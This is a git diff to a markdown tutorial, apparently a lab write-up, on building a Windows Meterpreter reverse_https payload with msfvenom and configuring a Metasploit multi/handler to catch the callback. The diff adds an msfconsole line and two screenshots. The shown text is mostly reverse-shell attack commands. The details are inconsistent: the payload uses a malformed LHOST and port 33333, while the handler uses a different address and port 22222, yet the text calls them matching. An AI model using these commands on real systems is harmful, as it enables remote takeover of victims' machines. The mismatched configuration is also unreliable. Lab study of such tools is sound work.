@@ -28,6 +28,7 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.17.25 LPORT=33333 -f 
 
 #### Configure the Listener/Handler:
 ```
+msfconsole -q
 use exploit/multi/handler
 set payload windows/x64/meterpreter/reverse_https
 set LHOST 10.0.17.25
@@ -45,6 +46,11 @@ exploit
 `set LPORT 22222`- This sets the port that the handler listens on, matching the payload’s LPORT so the callback connects.
 
 `exploit`- Makes the handler listen, launching the module and waiting for the session.
+
+* Output Screenshots:
+<img width="965" height="595" alt="image" src="https://github.com/user-attachments/assets/6807e191-7439-4330-b8b0-747233c68563" />
+
+* <img width="868" height="310" alt="image" src="https://github.com/user-attachments/assets/e422bcc2-f589-46c6-bd84-de17765f5e10" />
 
 
 
